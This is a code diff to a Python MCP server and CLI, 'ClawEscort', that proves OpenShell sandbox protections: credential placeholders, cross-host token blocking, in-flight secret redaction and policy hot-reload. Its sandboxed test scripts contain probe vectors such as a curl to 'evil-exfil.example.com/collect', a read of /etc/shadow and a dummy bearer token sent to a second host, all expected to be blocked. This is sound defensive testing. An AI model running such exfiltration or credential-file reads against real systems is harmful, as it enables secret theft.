@@ -27,6 +27,9 @@ from typing import Any, Dict, List, Optional, Tuple
 REPO_ROOT = Path(__file__).resolve().parent.parent
 DEFAULT_POLICY = Path(os.environ.get("CLAWESCORT_STRICT_POLICY", str(REPO_ROOT / "policy" / "clawescort-strict.yaml")))
 GITHUB_RO_POLICY = Path(os.environ.get("CLAWESCORT_GITHUB_POLICY", str(REPO_ROOT / "policy" / "clawescort-github-ro.yaml")))
+PROVIDER_PROFILE_PATH = Path(os.environ.get("CLAWESCORT_PROVIDER_PROFILE", str(REPO_ROOT / "policy" / "clawescort-provider-profile.yaml")))
+CROSSHOST_POLICY = Path(os.environ.get("CLAWESCORT_CROSSHOST_POLICY", str(REPO_ROOT / "policy" / "clawescort-crosshost.yaml")))
+DLP_REGEX_POLICY = Path(os.environ.get("CLAWESCORT_DLP_POLICY", str(REPO_ROOT / "policy" / "clawescort-dlp-regex.yaml")))
 DEFAULT_TEST_REPO = os.environ.get("CLAWESCORT_TEST_REPO", "octocat/Hello-World")
 OPENSHELL_BIN = os.environ.get("OPENSHELL_BIN") or shutil.which("openshell") or "/usr/bin/openshell"
 
@@ -214,18 +217,260 @@ print("CLAWESCORT_JSON:" + json.dumps({"allowed_tmp_write": allowed_ok, "vectors
     }
 
 
+def _collect_ocsf_lines(sandbox_name: str, limit: int = 8) -> List[str]:
+    rc, out, _ = _run([OPENSHELL_BIN, "logs", sandbox_name, "--source", "sandbox"], timeout=10)
+    if rc != 0:
+        return []
+    lines = [ln.strip() for ln in out.splitlines() if "[OCSF" in ln or "[ocsf]" in ln]
+    return lines[-limit:]
+
+
+def tool_escort_secretless_proof() -> Dict[str, Any]:
+    """Prove OpenShell Providers v2 secretless credential injection + cross-host fail-closed + binary attribution."""
+    suffix = uuid.uuid4().hex[:6]
+    prov_name = f"ce-prov-{suffix}"
+    sb_name = f"ce-sec-{suffix}"
+    dummy_secret = f"SUPER_SECRET_SANTA_TOKEN_{suffix}"
+    t0 = time.monotonic()
+
+    rc_imp, out_imp, err_imp = _run([OPENSHELL_BIN, "profile", "import", "-f", str(PROVIDER_PROFILE_PATH)], timeout=15)
+    if rc_imp != 0 and "already exists" not in (out_imp + err_imp).lower():
+        return {"error": f"profile import failed: {(out_imp + err_imp).strip()[:200]}"}
+
+    rc_pr, out_pr, err_pr = _run(
+        [
+            OPENSHELL_BIN, "provider", "create",
+            "--name", prov_name,
+            "--type", "clawescort-httpbin",
+            "--credential", f"ESCORT_API_TOKEN={dummy_secret}",
+        ],
+        timeout=15,
+    )
+    if rc_pr != 0:
+        return {"error": f"provider create failed: {(out_pr + err_pr).strip()[:200]}"}
+
+    test_py = f'''
+import json, os, subprocess, urllib.request
+
+secret_plain = {dummy_secret!r}
+env_val = os.environ.get("ESCORT_API_TOKEN", "")
+checks = [
+    {{
+        "vector": "env_holds_placeholder_only",
+        "category": "secretless_credstore",
+        "expected": "BLOCK",
+        "actual": "BLOCK" if (env_val.startswith("openshell:resolve:env:") and secret_plain not in env_val) else "ALLOW",
+        "passed": env_val.startswith("openshell:resolve:env:") and secret_plain not in env_val,
+        "detail": f"ESCORT_API_TOKEN={{env_val[:64]}}" if env_val else "missing env var",
+    }}
+]
+
+# 1. Authorized endpoint receives real secret injected out-of-band
+p_ok = subprocess.run(
+    ["/usr/bin/curl", "-sS", "-m", "12", "-w", "\\nHTTP_CODE:%{{http_code}}",
+     "-H", f"Authorization: Bearer {{env_val}}", "https://httpbin.org/headers"],
+    capture_output=True, text=True,
+)
+body_ok, _, code_ok = p_ok.stdout.rpartition("\\nHTTP_CODE:")
+injected = (code_ok.strip() == "200" and secret_plain in body_ok)
+checks.append({{
+    "vector": "authorized_endpoint_secret_injected",
+    "category": "secretless_credstore",
+    "expected": "ALLOW",
+    "actual": "ALLOW" if injected else "BLOCK",
+    "passed": injected,
+    "detail": f"HTTP {{code_ok.strip()}} — upstream received injected Bearer token" if injected else (p_ok.stderr.strip() or body_ok[:120]),
+}})
+
+# 2. Cross-host exfil of placeholder to an ALLOWED second host fails closed (403 credential_endpoint_mismatch)
+p_ex = subprocess.run(
+    ["/usr/bin/curl", "-sS", "-m", "12", "-w", "\\nHTTP_CODE:%{{http_code}}",
+     "-H", f"Authorization: Bearer {{env_val}}", "https://postman-echo.com/headers"],
+    capture_output=True, text=True,
+)
+body_ex, _, code_ex = p_ex.stdout.rpartition("\\nHTTP_CODE:")
+mismatch_blocked = (code_ex.strip() == "403" and "credential_endpoint_mismatch" in body_ex)
+checks.append({{
+    "vector": "crosshost_exfil_blocked",
+    "category": "credential_endpoint_mismatch",
+    "expected": "BLOCK",
+    "actual": "BLOCK" if mismatch_blocked else "ALLOW",
+    "passed": mismatch_blocked,
+    "detail": f"HTTP {{code_ex.strip()}} credential_endpoint_mismatch" if mismatch_blocked else f"HTTP {{code_ex.strip()}} {{body_ex[:100]}}",
+}})
+
+# 3. L7 read-only blocks POST on the same provider endpoint
+p_post = subprocess.run(
+    ["/usr/bin/curl", "-sS", "-m", "10", "-X", "POST", "-d", "{{}}", "-w", "\\nHTTP_CODE:%{{http_code}}",
+     "-H", f"Authorization: Bearer {{env_val}}", "https://httpbin.org/post"],
+    capture_output=True, text=True,
+)
+body_p, _, code_p = p_post.stdout.rpartition("\\nHTTP_CODE:")
+post_blocked = (code_p.strip() == "403")
+checks.append({{
+    "vector": "l7_provider_post_blocked",
+    "category": "l7_method_deny",
+    "expected": "BLOCK",
+    "actual": "BLOCK" if post_blocked else "ALLOW",
+    "passed": post_blocked,
+    "detail": f"HTTP {{code_p.strip()}} policy_denied (POST blocked)" if post_blocked else f"HTTP {{code_p.strip()}}",
+}})
+
+# 4. Binary attribution: python3 calling the EXACT SAME allowed URL is blocked (only /usr/bin/curl allowed)
+try:
+    urllib.request.urlopen("https://httpbin.org/headers", timeout=5)
+    bin_blocked = False
+    bin_detail = "UNEXPECTED ALLOW"
+except Exception as e:
+    bin_blocked = True
+    bin_detail = f"{{type(e).__name__}}: {{e}}"[:140]
+checks.append({{
+    "vector": "wrong_binary_python3_blocked",
+    "category": "binary_attribution",
+    "expected": "BLOCK",
+    "actual": "BLOCK" if bin_blocked else "ALLOW",
+    "passed": bin_blocked,
+    "detail": bin_detail,
+}})
+
+print("CE_JSON:" + json.dumps(checks))
+'''
+    b64 = base64.b64encode(test_py.encode()).decode("ascii")
+    try:
+        rc, out, err = _run(
+            [
+                OPENSHELL_BIN, "sandbox", "create",
+                "--name", sb_name,
+                "--from", SANDBOX_IMAGE,
+                "--no-keep", "--no-tty",
+                "--provider", prov_name,
+                "--policy", str(CROSSHOST_POLICY),
+                "--", "sh", "-c", f"printf '%s' '{b64}' | base64 -d | python3 -",
+            ],
+            timeout=90,
+        )
+        checks: List[Dict[str, Any]] = []
+        for ln in out.splitlines():
+            if ln.startswith("CE_JSON:"):
+                checks = json.loads(ln.split("CE_JSON:", 1)[1])
+                break
+        passed = sum(1 for c in checks if isinstance(c, dict) and c.get("passed"))
+        return {
+            "sandbox": sb_name,
+            "provider": prov_name,
+            "policy": "clawescort-provider-profile.yaml + clawescort-crosshost.yaml",
+            "elapsed_s": round(time.monotonic() - t0, 2),
+            "score": f"{passed}/{len(checks)}",
+            "all_passed": len(checks) == 5 and passed == 5,
+            "checks": checks,
+        }
+    finally:
+        _run([OPENSHELL_BIN, "sandbox", "delete", sb_name], timeout=15)
+        _run([OPENSHELL_BIN, "provider", "delete", prov_name], timeout=15)
+
+
+def tool_escort_dlp_redaction_proof() -> Dict[str, Any]:
+    """Prove live in-flight secret redaction via openshell/regex supervisor middleware + OCSF finding telemetry."""
+    sb_name = f"ce-dlp-{uuid.uuid4().hex[:6]}"
+    leaked_key = "sk-santa-secret-key-1234567890abcdef"
+    t0 = time.monotonic()
+    proc: Optional[subprocess.Popen[bytes]] = None
+    try:
+        try:
+            proc = subprocess.Popen(
+                [
+                    OPENSHELL_BIN, "sandbox", "create",
+                    "--name", sb_name,
+                    "--from", SANDBOX_IMAGE,
+                    "--policy", str(DLP_REGEX_POLICY),
+                    "--", "sleep", "60",
+                ],
+                stdout=subprocess.DEVNULL,
+                stderr=subprocess.DEVNULL,
+            )
+        except FileNotFoundError:
+            return {"error": f"openshell executable not found: {OPENSHELL_BIN}"}
+
+        ready = False
+        for _ in range(30):
+            _, out_ls, _ = _run([OPENSHELL_BIN, "sandbox", "list"], timeout=10)
+            if any(sb_name in ln and "Ready" in ln for ln in out_ls.splitlines()):
+                ready = True
+                break
+            time.sleep(0.4)
+        if not ready:
+            return {"error": f"sandbox {sb_name} did not become Ready in time"}
+
+        dlp_py = f'''
+import json, subprocess
+payload = json.dumps({{"note": "holiday log", "leaked_token": {leaked_key!r}}})
+p = subprocess.run(
+    ["/usr/bin/curl", "-sS", "-m", "12", "-X", "POST",
+     "-H", "Content-Type: application/json",
+     "-d", payload, "https://postman-echo.com/post"],
+    capture_output=True, text=True,
+)
+body = p.stdout
+redacted = ("[REDACTED]" in body) and ({leaked_key!r} not in body)
+print("CE_JSON:" + json.dumps({{
+    "redacted_in_flight": redacted,
+    "upstream_received_excerpt": body[:240],
+    "stderr": p.stderr.strip()[:160],
+}}))
+'''
+        b64 = base64.b64encode(dlp_py.encode()).decode("ascii")
+        _, out_ex, _ = _run(
+            [OPENSHELL_BIN, "sandbox", "exec", sb_name, "--", "sh", "-c", f"printf '%s' '{b64}' | base64 -d | python3 -"],
+            timeout=30,
+        )
+        parsed: Dict[str, Any] = {}
+        for ln in out_ex.splitlines():
+            if ln.startswith("CE_JSON:"):
+                parsed = json.loads(ln.split("CE_JSON:", 1)[1])
+                break
+        ocsf = _collect_ocsf_lines(sb_name)
+        redacted = bool(parsed.get("redacted_in_flight"))
+        finding_seen = any("FINDING:CREATE" in ln or "regex" in ln for ln in ocsf)
+        checks = [
+            {
+                "vector": "in_flight_sk_token_redacted",
+                "category": "openshell_regex_dlp",
+                "expected": "BLOCK",
+                "actual": "BLOCK" if redacted else "ALLOW",
+                "passed": redacted,
+                "detail": "sk-santa-secret-key-... scrubbed to [REDACTED] before leaving sandbox" if redacted else parsed.get("stderr", "not redacted"),
+            },
+            {
+                "vector": "ocsf_dlp_finding_emitted",
+                "category": "ocsf_telemetry",
+                "expected": "ALLOW",
+                "actual": "ALLOW" if finding_seen else "BLOCK",
+                "passed": finding_seen,
+                "detail": next((ln for ln in ocsf if "FINDING:CREATE" in ln or "regex" in ln), "no OCSF finding line"),
+            },
+        ]
+        passed = sum(1 for c in checks if c["passed"])
+        return {
+            "sandbox": sb_name,
+            "policy": "clawescort-dlp-regex.yaml (openshell/regex mode: redact)",
+            "elapsed_s": round(time.monotonic() - t0, 2),
+            "score": f"{passed}/{len(checks)}",
+            "all_passed": passed == len(checks),
+            "checks": checks,
+            "ocsf_events": ocsf,
+        }
+    finally:
+        if proc is not None:
+            proc.terminate()
+            try:
+                proc.wait(timeout=3)
+            except subprocess.TimeoutExpired:
+                proc.kill()
+            _run([OPENSHELL_BIN, "sandbox", "delete", sb_name], timeout=20)
+
+
 def tool_escort_autonomous_hotreload(repo_slug: str = DEFAULT_TEST_REPO) -> Dict[str, Any]:
-    """Zero-human-in-the-loop live NVIDIA OpenShell policy hot-reload on ONE running sandbox.
-
-    1. Starts a live sandbox under `clawescort-strict.yaml` (zero egress).
-    2. Proves `GET api.github.com/repos/<slug>` is BLOCKED under strict policy.
-    3. Autonomously hot-reloads `clawescort-github-ro.yaml` onto the SAME running sandbox via `openshell policy set`.
-    4. Proves `GET /repos/<slug>` is now ALLOWED (HTTP 200), while `POST`, `GET /user`, external exfil, and Landlock `/etc/shadow` remain BLOCKED.
-    5. Destroys the sandbox cleanly.
-    """
-    if not re.fullmatch(r"[A-Za-z0-9_.-]+/[A-Za-z0-9_.-]+", repo_slug):
-        return {"error": f"invalid repo_slug: {repo_slug}"}
-
+    """Zero-restart 3-phase OpenShell policy lifecycle on ONE live sandbox: v1 strict -> v2 JIT read-only -> v3 auto-revoke."""
     name = f"ce-hot-{uuid.uuid4().hex[:6]}"
     t0 = time.monotonic()
 
@@ -245,112 +490,108 @@ def tool_escort_autonomous_hotreload(repo_slug: str = DEFAULT_TEST_REPO) -> Dict
         try:
             proc = subprocess.Popen(
                 [
-                    OPENSHELL_BIN,
-                    "sandbox",
-                    "create",
-                    "--name",
-                    name,
-                    "--from",
-                    SANDBOX_IMAGE,
-                    "--policy",
-                    str(DEFAULT_POLICY),
-                    "--",
-                    "sleep",
-                    "90",
+                    OPENSHELL_BIN, "sandbox", "create",
+                    "--name", name,
+                    "--from", SANDBOX_IMAGE,
+                    "--policy", str(DEFAULT_POLICY),
+                    "--", "sleep", "120",
                 ],
                 stdout=subprocess.DEVNULL,
                 stderr=subprocess.DEVNULL,
             )
         except FileNotFoundError:
             return {"error": f"openshell executable not found: {OPENSHELL_BIN}"}
-        # Wait until sandbox is Ready (usually 2-4 seconds)
+
         ready = False
         for _ in range(30):
-            rc_ls, out_ls, _ = _run([OPENSHELL_BIN, "sandbox", "list"], timeout=10)
-            for ln in out_ls.splitlines():
-                if name in ln and "Ready" in ln:
-                    ready = True
-                    break
-            if ready:
+            _, out_ls, _ = _run([OPENSHELL_BIN, "sandbox", "list"], timeout=10)
+            if any(name in ln and "Ready" in ln for ln in out_ls.splitlines()):
+                ready = True
                 break
-            time.sleep(0.5)
+            time.sleep(0.4)
         if not ready:
             return {"error": f"sandbox {name} did not become Ready in time"}
 
-        # Phase 1: Under strict zero-egress policy, GitHub GET MUST be blocked
-        before_py = f'''
+        # Phase 1 (v1 strict): write zero-restart marker + prove egress is blocked
+        p1_py = '''
 import json, subprocess
-p = subprocess.run(
-    ["/usr/bin/curl", "-sS", "-m", "5", "-o", "/tmp/r1", "-w", "%{{http_code}}",
-     "-H", "User-Agent: clawescort", "https://api.github.com/repos/{repo_slug}"],
-    capture_output=True, text=True
-)
+open("/tmp/zero-restart-marker", "w").write("alive")
+p = subprocess.run(["/usr/bin/curl", "-sS", "-m", "5", "-o", "/tmp/r1", "-w", "%{http_code}", "https://postman-echo.com/get"], capture_output=True, text=True)
 code = p.stdout.strip()
 allowed = (p.returncode == 0 and code.startswith("2"))
-detail = f"HTTP {{code}}" if code and code != "000" else (p.stderr.strip() or f"exit {{p.returncode}}")
-print("CE_JSON:" + json.dumps({{"vector":"before_hotreload_github_get","category":"strict_zero_egress","expected":"BLOCK","actual":"ALLOW" if allowed else "BLOCK","passed":not allowed,"detail":detail[:160]}}))
+detail = f"HTTP {code}" if code and code != "000" else (p.stderr.strip() or f"exit {p.returncode}")
+print("CE_JSON:" + json.dumps({"vector":"v1_strict_egress_blocked","category":"strict_zero_egress","expected":"BLOCK","actual":"ALLOW" if allowed else "BLOCK","passed":not allowed,"detail":detail[:160]}))
 '''
-        phase1 = sexec_json(before_py)
+        phase1 = sexec_json(p1_py)
 
-        # Phase 2: Autonomous live hot-reload onto the SAME running sandbox
-        rc_set, out_set, err_set = _run(
-            [OPENSHELL_BIN, "policy", "set", name, "--policy", str(GITHUB_RO_POLICY), "--wait"],
-            timeout=25,
+        # Phase 2 (v1 -> v2): live hot-reload read-only endpoint for /usr/bin/curl only
+        rc_v2, out_v2, err_v2 = _run(
+            [
+                OPENSHELL_BIN, "policy", "update", name,
+                "--add-endpoint", "postman-echo.com:443:read-only:rest:enforce",
+                "--binary", "/usr/bin/curl",
+                "--rule-name", "jit_window",
+                "--wait",
+            ],
+            timeout=30,
         )
-        if rc_set != 0:
-            # Fallback if --wait is unsupported in this CLI version
-            rc_set, out_set, err_set = _run(
-                [OPENSHELL_BIN, "policy", "set", name, "--policy", str(GITHUB_RO_POLICY)],
-                timeout=20,
-            )
-            for _ in range(20):
-                _, pget, _ = _run([OPENSHELL_BIN, "policy", "get", name], timeout=10)
-                if "Version:" in pget and "2" in pget and "Effective" in pget:
-                    break
-                time.sleep(0.5)
 
-        # Phase 3: Re-test on the SAME sandbox — GET /repos/** allowed, POST & /user & exfil & Landlock still blocked
-        after_py = f'''
+        p2_py = '''
 import json, subprocess
 
-def curl_check(name, category, expect_allow, args):
-    p = subprocess.run(
-        ["/usr/bin/curl", "-sS", "-m", "8", "-o", "/tmp/r2", "-w", "%{{http_code}}"] + args,
-        capture_output=True, text=True
-    )
+def curl_check(vec, cat, expect_allow, args):
+    p = subprocess.run(["/usr/bin/curl", "-sS", "-m", "10", "-o", "/tmp/r2", "-w", "%{http_code}"] + args, capture_output=True, text=True)
     code = p.stdout.strip()
     allowed = (p.returncode == 0 and code.startswith("2"))
-    detail = f"HTTP {{code}}" if code and code != "000" else (p.stderr.strip() or f"exit {{p.returncode}}")
-    return {{"vector":name,"category":category,"expected":"ALLOW" if expect_allow else "BLOCK","actual":"ALLOW" if allowed else "BLOCK","passed":(allowed==expect_allow),"detail":detail[:160]}}
+    detail = f"HTTP {code}" if code and code != "000" else (p.stderr.strip() or f"exit {p.returncode}")
+    return {"vector":vec,"category":cat,"expected":"ALLOW" if expect_allow else "BLOCK","actual":"ALLOW" if allowed else "BLOCK","passed":(allowed==expect_allow),"detail":detail[:160]}
 
+marker_ok = open("/tmp/zero-restart-marker").read().strip() == "alive"
 out = [
-    curl_check("after_hotreload_github_get", "l7_hotreload_allow", True, ["-H", "User-Agent: clawescort", "https://api.github.com/repos/{repo_slug}"]),
-    curl_check("after_hotreload_github_post", "l7_method_deny", False, ["-X", "POST", "-H", "User-Agent: clawescort", "-d", "{{}}", "https://api.github.com/repos/{repo_slug}/issues"]),
-    curl_check("after_hotreload_github_user", "l7_path_deny", False, ["-H", "User-Agent: clawescort", "https://api.github.com/user"]),
-    curl_check("after_hotreload_exfil_domain", "egress_default_deny", False, ["https://evil-exfil.example.com/collect"]),
+    curl_check("v2_jit_get_allowed", "l7_hotreload_allow", True, ["https://postman-echo.com/get"]),
+    curl_check("v2_jit_post_blocked", "l7_method_deny", False, ["-X", "POST", "-d", "{}", "https://postman-echo.com/post"]),
+    curl_check("v2_exfil_domain_blocked", "egress_default_deny", False, ["https://evil-exfil.example.com/collect"]),
 ]
 try:
     open("/etc/shadow").read(16)
-    fs_ok = False
-    fs_d = "UNEXPECTED READ"
+    fs_ok, fs_d = False, "UNEXPECTED READ"
 except Exception as e:
-    fs_ok = True
-    fs_d = f"{{type(e).__name__}}: {{e}}"[:160]
-out.append({{"vector":"after_hotreload_landlock_shadow","category":"landlock_immutable","expected":"BLOCK","actual":"BLOCK" if fs_ok else "ALLOW","passed":fs_ok,"detail":fs_d}})
+    fs_ok, fs_d = True, f"{type(e).__name__}: {e}"[:160]
+out.append({"vector":"v2_landlock_shadow_blocked","category":"landlock_immutable","expected":"BLOCK","actual":"BLOCK" if fs_ok else "ALLOW","passed":fs_ok,"detail":fs_d})
+out.append({"vector":"zero_restart_marker_intact","category":"live_hotreload","expected":"ALLOW","actual":"ALLOW" if marker_ok else "BLOCK","passed":marker_ok,"detail":"same sandbox state preserved across policy v1 -> v2"})
 print("CE_JSON:" + json.dumps(out))
 '''
-        phase3 = sexec_json(after_py)
-        checks = [phase1] + (phase3 if isinstance(phase3, list) else [])
+        phase2 = sexec_json(p2_py)
+
+        # Phase 3 (v2 -> v3): auto-revoke back to strict zero-egress on the SAME sandbox
+        rc_v3, out_v3, err_v3 = _run(
+            [OPENSHELL_BIN, "policy", "update", name, "--remove-rule", "jit_window", "--wait"],
+            timeout=30,
+        )
+
+        p3_py = '''
+import json, subprocess
+marker_ok = open("/tmp/zero-restart-marker").read().strip() == "alive"
+p = subprocess.run(["/usr/bin/curl", "-sS", "-m", "5", "-o", "/tmp/r3", "-w", "%{http_code}", "https://postman-echo.com/get"], capture_output=True, text=True)
+code = p.stdout.strip()
+allowed = (p.returncode == 0 and code.startswith("2"))
+detail = f"HTTP {code}" if code and code != "000" else (p.stderr.strip() or f"exit {p.returncode}")
+print("CE_JSON:" + json.dumps({"vector":"v3_auto_revoked_blocked","category":"auto_revoke_zero_egress","expected":"BLOCK","actual":"ALLOW" if allowed else "BLOCK","passed":(not allowed) and marker_ok,"detail":f"{detail[:130]} (marker intact={marker_ok})"}))
+'''
+        phase3 = sexec_json(p3_py)
+        ocsf = _collect_ocsf_lines(name)
+        checks = [phase1] + (phase2 if isinstance(phase2, list) else []) + [phase3]
         passed = sum(1 for c in checks if isinstance(c, dict) and c.get("passed"))
         return {
             "sandbox": name,
-            "policy": "clawescort-strict.yaml -> clawescort-github-ro.yaml (live hot-reload)",
-            "hotreload_ok": rc_set == 0,
-            "hotreload_output": (out_set + err_set).strip()[:200],
+            "policy": "v1 strict -> v2 JIT read-only -> v3 auto-revoked (zero restart)",
+            "hotreload_ok": rc_v2 == 0 and rc_v3 == 0,
+            "hotreload_output": f"{(out_v2 + err_v2).strip()[:120]} | {(out_v3 + err_v3).strip()[:120]}",
             "elapsed_s": round(time.monotonic() - t0, 2),
             "score": f"{passed}/{len(checks)}",
-            "all_passed": rc_set == 0 and len(checks) == 6 and passed == 6,
+            "all_passed": rc_v2 == 0 and rc_v3 == 0 and len(checks) == 7 and passed == 7,
             "checks": checks,
+            "ocsf_events": ocsf,
         }
     finally:
         if proc is not None:
@@ -688,6 +929,16 @@ MCP_TOOLS = [
         },
     },
     {
+        "name": "escort_secretless_proof",
+        "description": "Prove NVIDIA OpenShell Providers v2 secretless credential injection (opaque placeholder in sandbox, real token injected out-of-band on exact endpoint, 403 credential_endpoint_mismatch on cross-host exfil, L7 POST deny, and binary attribution).",
+        "inputSchema": {"type": "object", "properties": {}, "additionalProperties": False},
+    },
+    {
+        "name": "escort_dlp_redaction_proof",
+        "description": "Prove live in-flight secret redaction via openshell/regex supervisor middleware (scrubs leaked sk-... token to [REDACTED] in allowed POST body) and OCSF FINDING:CREATE telemetry.",
+        "inputSchema": {"type": "object", "properties": {}, "additionalProperties": False},
+    },
+    {
         "name": "escort_l7_probe",
         "description": "Prove fine-grained NVIDIA OpenShell L7 HTTP method/path enforcement (GET /repos/** allowed, POST /repos/** & GET /user & external domains blocked, Landlock FS enforced).",
         "inputSchema": {
@@ -747,6 +998,10 @@ def _dispatch_tool(name: str, args: Dict[str, Any]) -> Dict[str, Any]:
         return tool_escort_policy_status()
     if name == "escort_security_probe":
         return tool_escort_security_probe()
+    if name == "escort_secretless_proof":
+        return tool_escort_secretless_proof()
+    if name == "escort_dlp_redaction_proof":
+        return tool_escort_dlp_redaction_proof()
     if name == "escort_l7_probe":
         return tool_escort_l7_probe(args.get("repo_slug", DEFAULT_TEST_REPO))
     if name == "escort_autonomous_hotreload":
@@ -832,7 +1087,7 @@ def serve_mcp_stdio() -> None:
 
 def main() -> int:
     ap = argparse.ArgumentParser(description="ClawEscort — OpenClaw + NVIDIA OpenShell MCP Server & CLI")
-    ap.add_argument("--cli", choices=["status", "probe", "l7-probe", "hotreload", "audit", "fix-demo"], help="Run a CLI action instead of MCP stdio server")
+    ap.add_argument("--cli", choices=["status", "probe", "secretless", "dlp", "l7-probe", "hotreload", "audit", "fix-demo"], help="Run a CLI action instead of MCP stdio server")
     ap.add_argument("--repo", help="Repo path for --cli audit")
     ap.add_argument("--cmd", default="python3 -m unittest -v", help="Test command for --cli audit")
     args = ap.parse_args()
@@ -845,6 +1100,10 @@ def main() -> int:
         out = tool_escort_policy_status()
     elif args.cli == "probe":
         out = tool_escort_security_probe()
+    elif args.cli == "secretless":
+        out = tool_escort_secretless_proof()
+    elif args.cli == "dlp":
+        out = tool_escort_dlp_redaction_proof()
     elif args.cli == "l7-probe":
         out = tool_escort_l7_probe()
     elif args.cli == "hotreload":
